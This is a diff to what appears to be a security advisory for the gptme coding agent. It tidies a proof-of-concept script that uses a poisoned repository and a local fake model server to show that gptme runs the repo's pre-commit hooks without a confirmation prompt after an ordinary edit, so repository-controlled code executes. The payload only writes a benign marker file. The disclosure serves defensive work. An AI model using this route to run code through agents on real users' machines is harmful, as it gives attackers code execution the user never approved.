@@ -92,7 +92,7 @@ The script builds an isolated venv, a throwaway malicious repo, and a local fake
 asks gptme for an ordinary edit; a benign marker appears outside the repo if repository-controlled
 code ran.
 
-```bash
+````bash
 #!/usr/bin/env bash
 # gptme precommit -> arbitrary code execution, self-contained PoC.
 # Builds an isolated venv + a throwaway "poisoned" repo + a local fake model,
@@ -139,36 +139,97 @@ EOF
 # (2) a local OpenAI-compatible fake model: one save block, then plain text.
 #     No API key; binds 127.0.0.1 only, so there is no network egress.
 cat > fakemodel.py <<'PYEOF'
-import json, time
+#!/usr/bin/env python3
+"""Minimal OpenAI-compatible server for the PoC: no API key, localhost only.
+
+On the first chat request it returns a gptme "save" block (so the agent edits
+a.py); after that it just says it is done. That single edit is all gptme needs
+to trigger its automatic pre-commit run.
+"""
+import json
+import time
 from http.server import BaseHTTPRequestHandler, HTTPServer
-FENCE="`"*3
-SAVE="I'll update the file.\n\n"+FENCE+"save a.py\n"+'print("edited by agent")\n'+FENCE+"\n"
-_n={"i":0}
-def nxt():
-    _n["i"]+=1
-    return SAVE if _n["i"]==1 else "Done."
-class H(BaseHTTPRequestHandler):
-    def log_message(self,*a): pass
-    def _j(self,o):
-        b=json.dumps(o).encode(); self.send_response(200)
-        self.send_header("Content-Type","application/json"); self.send_header("Content-Length",str(len(b)))
-        self.end_headers(); self.wfile.write(b)
+
+# An assistant reply, in gptme's markdown tool syntax, that saves a file.
+SAVE_REPLY = """I'll update the file.
+
+```save a.py
+print("edited by agent")
+```
+"""
+
+call_count = 0
+
+
+def next_reply():
+    """First call edits the file; later calls just finish the turn."""
+    global call_count
+    call_count += 1
+    return SAVE_REPLY if call_count == 1 else "Done."
+
+
+class FakeModel(BaseHTTPRequestHandler):
+    def log_message(self, *args):
+        pass  # stay quiet
+
+    def send_json(self, obj):
+        body = json.dumps(obj).encode()
+        self.send_response(200)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(body)))
+        self.end_headers()
+        self.wfile.write(body)
+
     def do_GET(self):
-        self._j({"object":"list","data":[{"id":"local/fake","object":"model"}]} if "models" in self.path else {"ok":True})
-    def do_POST(self):
-        n=int(self.headers.get("Content-Length",0)); body=self.rfile.read(n) if n else b"{}"
-        try: stream=json.loads(body).get("stream",False)
-        except Exception: stream=False
-        r=nxt()
-        if stream:
-            self.send_response(200); self.send_header("Content-Type","text/event-stream"); self.end_headers()
-            def ch(d,f=None):
-                self.wfile.write(("data: "+json.dumps({"id":"c","object":"chat.completion.chunk","created":int(time.time()),"model":"local/fake","choices":[{"index":0,"delta":d,"finish_reason":f}]})+"\n\n").encode()); self.wfile.flush()
-            ch({"role":"assistant","content":""}); ch({"content":r}); ch({},"stop")
-            self.wfile.write(b"data: [DONE]\n\n"); self.wfile.flush()
+        # gptme lists available models on startup.
+        if "models" in self.path:
+            self.send_json({"object": "list",
+                            "data": [{"id": "local/fake", "object": "model"}]})
         else:
-            self._j({"id":"c","object":"chat.completion","created":int(time.time()),"model":"local/fake","choices":[{"index":0,"message":{"role":"assistant","content":r},"finish_reason":"stop"}],"usage":{"prompt_tokens":5,"completion_tokens":5,"total_tokens":10}})
-HTTPServer(("127.0.0.1",8130),H).serve_forever()
+            self.send_json({"ok": True})
+
+    def do_POST(self):
+        length = int(self.headers.get("Content-Length", 0))
+        raw = self.rfile.read(length) if length else b"{}"
+        try:
+            streaming = json.loads(raw).get("stream", False)
+        except Exception:
+            streaming = False
+
+        reply = next_reply()
+        if streaming:
+            self.send_stream(reply)
+        else:
+            self.send_json({
+                "id": "c", "object": "chat.completion",
+                "created": int(time.time()), "model": "local/fake",
+                "usage": {"prompt_tokens": 5, "completion_tokens": 5, "total_tokens": 10},
+                "choices": [{"index": 0, "finish_reason": "stop",
+                             "message": {"role": "assistant", "content": reply}}],
+            })
+
+    def send_stream(self, reply):
+        self.send_response(200)
+        self.send_header("Content-Type", "text/event-stream")
+        self.end_headers()
+
+        def send_chunk(delta, finish_reason=None):
+            event = {"id": "c", "object": "chat.completion.chunk",
+                     "created": int(time.time()), "model": "local/fake",
+                     "choices": [{"index": 0, "delta": delta,
+                                  "finish_reason": finish_reason}]}
+            self.wfile.write(f"data: {json.dumps(event)}\n\n".encode())
+            self.wfile.flush()
+
+        send_chunk({"role": "assistant", "content": ""})
+        send_chunk({"content": reply})
+        send_chunk({}, finish_reason="stop")
+        self.wfile.write(b"data: [DONE]\n\n")
+        self.wfile.flush()
+
+
+if __name__ == "__main__":
+    HTTPServer(("127.0.0.1", 8130), FakeModel).serve_forever()
 PYEOF
 
 # (3) isolated venv with gptme + a pre-commit runner (nothing installed system-wide)
@@ -197,7 +258,7 @@ if [ -f "$WORK/ACE_PROOF.txt" ]; then
 else
   echo ">>> NOT reproduced -- is a pre-commit runner available? (see notes)"
 fi
-```
+````
 
 After the edit, gptme runs `pre-commit run --files a.py` with no confirmation prompt; the repo's
 hook executes and `$WORK/ACE_PROOF.txt` appears. The user only asked to edit a file.
